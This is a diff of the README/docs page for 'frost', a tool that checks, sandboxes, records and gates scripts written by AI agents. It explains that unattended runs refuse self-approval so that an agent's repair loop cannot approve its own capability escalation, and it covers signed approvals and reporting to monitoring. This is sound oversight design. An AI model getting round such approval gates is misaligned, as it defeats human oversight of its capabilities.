+<td>An unattended run refuses <code>--approve</code> and <code>--ignore-approval</code>. A repair loop that can approve is one that approves its own capability escalation.</td>
+</tr>
+<tr>
+<td><strong>Signed approvals</strong></td>
+<td><code>--sign-with</code> binds an approval to a named approver and a commit; <code>require an approval signed by "..."</code> names who a host trusts. Verification never degrades: without the cipher, an unverifiable signature is refused.</td>
+</tr>
+<tr>
+<td><strong><code>--approve</code></strong></td>
+<td>Records what a script does today, then binds by default: a regeneration that does more is refused without any flag. A content hash fires on every edit, so it cannot be used on a script an agent rewrites. This fires only when the script gained a capability.</td>
+</tr>
+<tr>
+<td><strong>SARIF and an Action</strong></td>
+<td><code>--check --sarif</code> feeds GitHub code scanning, so a refusal appears on the diff line in front of the person merging rather than in a log nobody opens. <code>action.yml</code> wires check, explain, policy and approvals into six lines of workflow.</td>
+</tr>
+<tr>
+<td><strong><code>--policy-from</code></strong></td>
+<td>Writes a starter policy describing what a script already does. The policy engine was the most useful thing here and the least used, because the first step was a blank file.</td>
+</tr>
+<tr>
+<td><strong><code>--json</code> / <code>--repair</code></strong></td>
+<td>Every diagnostic as structured data with the edit attached, so the model that wrote the script can repair it without a human in the loop.</td>
+</tr>
+</tbody>
+</table>
+<h3 id="guide-the-lifecycle">The lifecycle</h3>
+<p>Each stage is optional, and each one narrows what the next has to trust:</p>
+<pre><code class="language-text">frost --check     s.frost      does it parse, and are the names real?
+frost --explain   s.frost      what could it possibly do?
+frost --policy p  s.frost      is that allowed here?
+frost --sandbox   s.frost      hold the boundary while it runs
+frost --record r  s.frost      write down what it actually did
+frost s.frost                 refuse it if it gained a capability
+frost --events e  s.frost     tell a monitoring system what happened
+</code></pre>
+<p>The first three cost about a millisecond and all happen before a single
+process starts. The fourth is enforced by the operating system. The fifth
+turns a run into a fixture.</p>
+<h3 id="guide-where-the-rest-is-documented">Where the rest is documented</h3>
+<ul>
+<li><strong><a href="LANGUAGE.md">LANGUAGE.md</a></strong>: the full reference and grammar.</li>
+<li><strong><a href="MODEL-SPEC.md">MODEL-SPEC.md</a></strong>: a prompt-sized spec, built to be pasted
+  into a system prompt so a model writes correct frost first time.</li>
+<li><strong><a href="CHANGELOG.md">CHANGELOG.md</a></strong>: what changed and why.</li>
+<li><strong><a href="CONTRIBUTING.md">CONTRIBUTING.md</a></strong>: how the pieces fit together.</li>
+<li><strong><a href="PLATFORM.md">PLATFORM.md</a></strong>: for the team that operates the machines:
+  what frost enforces, what it cannot, and what actually makes any of it
+  mandatory. The honest answer to that last one lives mostly outside frost.</li>
+<li><strong><a href="https://keithadler.github.io/frost/play.html">Try it in the browser</a></strong>,
+  the scratchpad, and below it frost itself compiled to WebAssembly. The same
+  Python the command line runs, so <code>--explain</code>, <code>--policy</code>, <code>--repair</code> and an
+  approval comparison answer exactly as they would in a terminal. Nothing to
+  install.</li>
+<li><strong><a href="https://keithadler.github.io/frost/docs.html">Reference</a></strong> and
+  <strong><a href="https://keithadler.github.io/frost/audit.html">a visual audit report</a></strong>.
+  (These are committed as <code>docs.html</code>, <code>audit.html</code> and <code>play.html</code> too, but
+  GitHub shows a committed page as source rather than rendering it, so the
+  links above are the ones to follow.)</li>
+</ul>
 <h2 id="guide-usage">Usage</h2>
 <pre><code class="language-text">frost script.frost [args...]     run a script
 frost --check script.frost       parse only, report errors
@@ -1184,7 +1283,7 @@ frostlang/
     repl.py           the --try scratchpad
     cli.py            driver and error reporting
 examples/             runnable scripts
-tests/                2387 tests, python3 -m pytest tests/ -q
+tests/                2416 tests, python3 -m pytest tests/ -q
     gen.py            generates valid frost, for the property tests
     golden/           recorded --explain output for every example
 LANGUAGE.md           full reference and grammar
@@ -1201,7 +1300,7 @@ action.yml            the GitHub Action
 editors/              syntax highlighting
 </code></pre>
 <h2 id="guide-status">Status</h2>
-<p>Version 0.11.0. The language runs, the examples are real, and 2387 tests cover
+<p>Version 0.12.0. The language runs, the examples are real, and 2416 tests cover
 lexing, parsing, chunk semantics, pattern matching, timeouts, process
 execution, pipe failure, static analysis, policy enforcement, and the
 injection property.</p>
